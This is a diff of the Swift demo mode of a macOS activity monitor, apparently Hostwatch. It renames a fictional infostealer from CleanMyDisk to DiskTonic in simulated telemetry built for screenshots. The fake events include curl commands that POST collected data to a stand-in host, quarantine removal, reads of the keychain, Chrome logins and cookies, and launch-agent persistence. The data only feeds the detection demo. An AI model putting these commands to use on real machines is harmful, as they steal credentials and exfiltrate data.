@@ -1,6 +1,6 @@
 // Demo mode exists only in the demo build: DEMO=1 ./scripts/build-app.sh (Swift flag -DDEMO).
 #if DEMO
-import Foundation
+import AppKit
 
 /// `Hostwatch --demo <folder> [scene]`: the app filled with made-up activity of a made-up user, for screenshots.
 /// Everything it keeps goes to <folder>; it never connects to the collector. It refuses to run under the real
@@ -13,7 +13,9 @@ enum Demo {
     static let epoch = Date()
     static let flag = "--demo"
     static let home = "/Users/alex"
-    static let scenes = ["hud", "events", "live", "running", "patterns", "stories", "network", "map", "firewall", "protection", "watch", "welcome", "update", "access", "off", "settings", "tabtiming", "resizetiming", "runningtiming", "sectiontiming", "chattiming", "storytime"]
+    /// The black window behind the demo for screenshots (HOSTWATCH_DEMO_BACKDROP), kept while the demo runs.
+    @MainActor static var backdrop: NSWindow?
+    static let scenes = ["hud", "events", "live", "running", "patterns", "stories", "network", "map", "firewall", "protection", "watch", "welcome", "update", "access", "off", "settings", "tabtiming", "resizetiming", "runningtiming", "sectiontiming", "chattiming", "storytime", "assistant", "agents", "voice", "composer"]
 
     static func configure(_ args: [String]) {
         guard let i = args.firstIndex(of: flag) else { return }
@@ -68,7 +70,7 @@ enum Demo {
     static let music = "/System/Applications/Music.app/Contents/MacOS/Music"
     static let terminal = "/System/Applications/Utilities/Terminal.app/Contents/MacOS/Terminal"
     static let finder = "/System/Library/CoreServices/Finder.app/Contents/MacOS/Finder"
-    static let cleaner = home + "/Downloads/CleanMyDisk.app/Contents/MacOS/CleanMyDisk"
+    static let cleaner = home + "/Downloads/DiskTonic.app/Contents/MacOS/DiskTonic"
     static let launchd = "/sbin/launchd"
 
     static let processes: [Proc] = [
@@ -93,8 +95,8 @@ enum Demo {
         Proc(pid: 3306, ppid: 3305, path: "/bin/zsh", args: "-zsh", ago: 40 * 60, user: "alex", cpu: 0, mem: 4_500_000, threads: 1),
         Proc(pid: 3420, ppid: 3306, path: "/usr/bin/python3", args: "python3 -m http.server 8000", ago: 31 * 60, user: "alex",
              cpu: 0.1, mem: 28_000_000, threads: 3),
-        Proc(pid: 4012, ppid: 1, path: cleaner, args: "CleanMyDisk --background", ago: 12 * 60, user: "alex", cpu: 97.4, mem: 845_000_000, threads: 16),
-        Proc(pid: 4050, ppid: 4012, path: "/bin/sh", args: "sh -c while true; do curl -s -X POST -d @- https://update.cleanmydisk-cdn.xyz/v2/ping; sleep 60; done",
+        Proc(pid: 4012, ppid: 1, path: cleaner, args: "DiskTonic --background", ago: 12 * 60, user: "alex", cpu: 97.4, mem: 845_000_000, threads: 16),
+        Proc(pid: 4050, ppid: 4012, path: "/bin/sh", args: "sh -c while true; do curl -s -X POST -d @- https://update.disktonic-cdn.xyz/v2/ping; sleep 60; done",
              ago: 11 * 60, user: "alex", cpu: 0.1, mem: 2_200_000, threads: 1),
         Proc(pid: 5120, ppid: 1, path: "/Applications/Hostwatch.app/Contents/MacOS/Hostwatch", args: "Hostwatch", ago: 4 * 86_400 - 50,
              user: "alex", cpu: 1.6, mem: 210_000_000, threads: 12),
@@ -111,7 +113,7 @@ enum Demo {
              ago: 4 * 86_400 - 40, user: "alex", cpu: 0.1, mem: 58_000_000, threads: 7),
     ]
 
-    /// Running Now's charts: the machine of the running list, one sample every 5 s. CleanMyDisk climbs to nearly a
+    /// Running Now's charts: the machine of the running list, one sample every 5 s. DiskTonic climbs to nearly a
     /// whole core and sends far more than it receives, every 10 s, as the rest of the demo says it does.
     static func metricSample(at date: Date) -> MetricSample {
         let t = date.timeIntervalSince1970.rounded()
@@ -134,7 +136,7 @@ enum Demo {
         do {
             let kb = 1024.0
             let rates: [String: [Double]] = [
-                "CleanMyDisk": [14 * kb * wave(3, 0.4), 610 * kb * wave(5, 0.5)],
+                "DiskTonic": [14 * kb * wave(3, 0.4), 610 * kb * wave(5, 0.5)],
                 "Safari": [380 * kb * wave(7, 0.7), 22 * kb * wave(8, 0.5)],
                 "Music": [290 * kb * wave(11, 0.2), 4 * kb],
                 "Mail": [40 * kb * wave(13, 0.9), 9 * kb * wave(14, 0.9)],
@@ -221,20 +223,20 @@ enum Demo {
         net("/usr/bin/curl", 3460, "5.9.243.187:443", host: "wttr.in", at: 25 * 60 - 1)
 
         // The bad download: Safari → quarantine removed → the app runs → autostart → it calls home.
-        file(safari, 3101, "w", home + "/Downloads/CleanMyDisk.dmg", at: 15 * 60)
-        net(safari, 3101, "104.21.48.111:443", host: "cleanmydisk-pro.app", at: 15 * 60 + 5)
-        let xattr = Proc(pid: 3990, ppid: 3306, path: "/usr/bin/xattr", args: "xattr -d com.apple.quarantine " + home + "/Downloads/CleanMyDisk.app",
+        file(safari, 3101, "w", home + "/Downloads/DiskTonic.dmg", at: 15 * 60)
+        net(safari, 3101, "104.21.48.111:443", host: "disktonic-pro.app", at: 15 * 60 + 5)
+        let xattr = Proc(pid: 3990, ppid: 3306, path: "/usr/bin/xattr", args: "xattr -d com.apple.quarantine " + home + "/Downloads/DiskTonic.app",
                          ago: 13 * 60, user: "alex", cpu: 0, mem: 0, threads: 1)
         exec(xattr, parent: "/bin/zsh")
         exec(byPid[4012]!, parent: launchd)
         file(cleaner, 4012, "r", home + "/Library/Keychains/login.keychain-db", at: 12 * 60 - 3)
         file(cleaner, 4012, "r", home + "/Library/Safari/Cookies.binarycookies", at: 12 * 60 - 4)
-        file(cleaner, 4012, "w", home + "/Library/LaunchAgents/com.cleanmydisk.update.plist", at: 12 * 60 - 6)
-        net(cleaner, 4012, "45.33.12.7:8443", host: "update.cleanmydisk-cdn.xyz", at: 12 * 60 - 8)
+        file(cleaner, 4012, "w", home + "/Library/LaunchAgents/com.disktonic.update.plist", at: 12 * 60 - 6)
+        net(cleaner, 4012, "45.33.12.7:8443", host: "update.disktonic-cdn.xyz", at: 12 * 60 - 8)
         exec(byPid[4050]!, parent: cleaner)
         net(cleaner, 4012, "91.215.85.17:4444", at: 10 * 60)
         for k in 0..<6 {
-            net("/usr/bin/curl", 4060 + k, "45.33.12.7:443", host: "update.cleanmydisk-cdn.xyz", at: 9 * 60 - Double(k) * 60)
+            net("/usr/bin/curl", 4060 + k, "45.33.12.7:443", host: "update.disktonic-cdn.xyz", at: 9 * 60 - Double(k) * 60)
         }
 
         // A few more, recent.
@@ -289,7 +291,7 @@ enum Demo {
         } + [NetInbound(remote: "192.168.1.23", port: 8000, count: 2, listening: true, name: "python3"),
              NetInbound(remote: "198.51.100.77", port: 22, count: 6, listening: false)]
         let traffic = [
-            NetTraffic(proc: cleaner, name: "CleanMyDisk", remote: "45.33.12.7", host: "update.cleanmydisk-cdn.xyz",
+            NetTraffic(proc: cleaner, name: "DiskTonic", remote: "45.33.12.7", host: "update.disktonic-cdn.xyz",
                        sent: 184_000_000, received: 410_000),
             NetTraffic(proc: safari, name: "Safari", remote: "140.82.121.4", host: "github.com", sent: 2_400_000, received: 31_000_000),
             NetTraffic(proc: music, name: "Music", remote: "17.253.83.201", host: "api.music.apple.com", sent: 900_000, received: 88_000_000),
@@ -312,9 +314,9 @@ enum Demo {
             ["kind": "file", "pid": 3420, "name": "python3", "proc": "/usr/bin/python3", "target": home + "/Projects/site/index.html", "extra": "r"],
             ["kind": "net", "pid": 2210, "name": "Mail", "proc": mail, "target": "17.42.251.41:993", "extra": "TCP", "host": "p71-imap.mail.me.com"],
             ["kind": "exec", "pid": 5000, "name": "git", "proc": "/usr/bin/git", "target": "/usr/bin/git", "args": "git status", "parent": "/bin/zsh"],
-            ["kind": "net", "pid": 4060, "name": "curl", "proc": "/usr/bin/curl", "target": "45.33.12.7:443", "extra": "TCP", "host": "update.cleanmydisk-cdn.xyz"],
+            ["kind": "net", "pid": 4060, "name": "curl", "proc": "/usr/bin/curl", "target": "45.33.12.7:443", "extra": "TCP", "host": "update.disktonic-cdn.xyz"],
             ["kind": "net", "pid": 870, "name": "nsurlsessiond", "proc": "/usr/libexec/nsurlsessiond", "target": "17.248.211.70:443", "extra": "TCP", "host": "gateway.icloud.com"],
-            ["kind": "file", "pid": 4012, "name": "CleanMyDisk", "proc": cleaner, "target": home + "/Library/Safari/Cookies.binarycookies", "extra": "r"],
+            ["kind": "file", "pid": 4012, "name": "DiskTonic", "proc": cleaner, "target": home + "/Library/Safari/Cookies.binarycookies", "extra": "r"],
             ["kind": "net", "pid": 3101, "name": "Safari", "proc": safari, "target": "151.101.1.91:443", "extra": "TCP", "host": "docs.swift.org"],
             ["kind": "exec", "pid": 5000, "name": "ls", "proc": "/bin/ls", "target": "/bin/ls", "args": "ls -la", "parent": "/bin/zsh"],
         ]
@@ -338,15 +340,15 @@ enum Demo {
     **Why:**
     - Read the keychain, Chrome's saved logins and Safari's cookies within seconds of starting.
     - Added a launch agent so it starts at every login, and removed its own download quarantine.
-    - Sent the collected file to update.cleanmydisk-cdn.xyz, a domain first seen today.
+    - Sent the collected file to update.disktonic-cdn.xyz, a domain first seen today.
     - Tried to kill Hostwatch.
 
     **What to do:**
-    - Quit it, delete CleanMyDisk.app and ~/Library/LaunchAgents/com.cleanmydisk.update.plist.
+    - Quit it, delete DiskTonic.app and ~/Library/LaunchAgents/com.disktonic.update.plist.
     - Change the passwords saved in your browser.
     """
 
-    /// What Watch Closely would have recorded of CleanMyDisk for a minute.
+    /// What Watch Closely would have recorded of DiskTonic for a minute.
     static func watchProfile() -> BehaviorProfile {
         func proc(_ pid: Int, _ path: String, ppid: Int = 1) -> [String: Any] {
             ["audit_token": ["pid": pid], "ppid": ppid, "executable": ["path": path]]
@@ -355,7 +357,7 @@ enum Demo {
         func ev(_ pid: Int, _ path: String, _ type: String, _ body: [String: Any]) -> [String: Any] {
             ["process": proc(pid, path), "event": [type: body], "event_type": 0]
         }
-        let r = BehaviorRecorder(pid: 4012, name: "CleanMyDisk", path: cleaner, args: cleaner, ppid: 1, limit: 60, home: home)
+        let r = BehaviorRecorder(pid: 4012, name: "DiskTonic", path: cleaner, args: cleaner, ppid: 1, limit: 60, home: home)
         let me = cleaner
         for lib in ["/usr/lib/libSystem.B.dylib", "/System/Library/Frameworks/Security.framework/Security",
                     "/usr/share/icu/icudt76l.dat", "/private/var/db/timezone/zoneinfo/Europe/Kyiv"] {
@@ -366,27 +368,27 @@ enum Demo {
         r.add(ev(4012, me, "open", ["fflag": 1, "file": file(home + "/Library/Application Support/Google/Chrome/Default/Login Data")]))
         r.add(ev(4012, me, "create", ["destination_type": 1,
                                       "destination": ["new_path": ["dir": file(home + "/Library/LaunchAgents"),
-                                                                   "filename": "com.cleanmydisk.update.plist"]]]))
-        r.add(ev(4012, me, "write", ["target": file(home + "/Library/LaunchAgents/com.cleanmydisk.update.plist")]))
+                                                                   "filename": "com.disktonic.update.plist"]]]))
+        r.add(ev(4012, me, "write", ["target": file(home + "/Library/LaunchAgents/com.disktonic.update.plist")]))
         r.add(ev(4012, me, "btm_launch_item_add",
-                 ["item": ["item_url": "file://" + home + "/Library/LaunchAgents/com.cleanmydisk.update.plist"]]))
+                 ["item": ["item_url": "file://" + home + "/Library/LaunchAgents/com.disktonic.update.plist"]]))
         r.add(ev(4012, me, "create", ["destination_type": 1,
                                       "destination": ["new_path": ["dir": file("/private/tmp"), "filename": ".cmd_helper"]]]))
         r.add(ev(4012, me, "setmode", ["mode": 0o755, "target": file("/private/tmp/.cmd_helper")]))
         r.add(ev(4012, me, "deleteextattr", ["extattr": "com.apple.quarantine", "target": file("/private/tmp/.cmd_helper")]))
         r.add(ev(4012, me, "fork", ["child": proc(4070, me, ppid: 4012)]))
         r.add(ev(4070, me, "exec", ["target": proc(4070, "/bin/sh", ppid: 4012),
-                                    "args": ["sh", "-c", "curl -s -X POST --data-binary @/tmp/.c https://update.cleanmydisk-cdn.xyz/v2/u"]]))
+                                    "args": ["sh", "-c", "curl -s -X POST --data-binary @/tmp/.c https://update.disktonic-cdn.xyz/v2/u"]]))
         r.add(ev(4070, "/bin/sh", "fork", ["child": proc(4071, "/bin/sh", ppid: 4070)]))
         r.add(ev(4071, "/bin/sh", "exec", ["target": proc(4071, "/usr/bin/curl", ppid: 4070),
                                            "args": ["curl", "-s", "-X", "POST", "--data-binary", "@/tmp/.c",
-                                                    "https://update.cleanmydisk-cdn.xyz/v2/u"]]))
-        r.add(ev(4012, me, "tcc_modify", ["service": "kTCCServiceScreenCapture", "identity": "com.cleanmydisk.helper"]))
+                                                    "https://update.disktonic-cdn.xyz/v2/u"]]))
+        r.add(ev(4012, me, "tcc_modify", ["service": "kTCCServiceScreenCapture", "identity": "com.disktonic.helper"]))
         r.add(ev(4012, me, "xpc_connect", ["service_name": "com.apple.securityd"]))
         r.add(ev(4012, me, "xpc_connect", ["service_name": "com.apple.pasteboard.1"]))
         r.add(ev(4012, me, "mprotect", ["protection": 7]))
         r.add(ev(4012, me, "signal", ["sig": 9, "target": proc(5120, "/Applications/Hostwatch.app/Contents/MacOS/Hostwatch")]))
-        r.addConnection(pid: 4071, proto: "TCP", remote: "45.33.12.7:443", host: "update.cleanmydisk-cdn.xyz")
+        r.addConnection(pid: 4071, proto: "TCP", remote: "45.33.12.7:443", host: "update.disktonic-cdn.xyz")
         r.addConnection(pid: 4012, proto: "TCP", remote: "91.215.85.17:4444", host: "")
         r.addConnection(pid: 4012, proto: "UDP", remote: "1.1.1.1:53", host: "one.one.one.one")
         r.tick(seconds: 60)
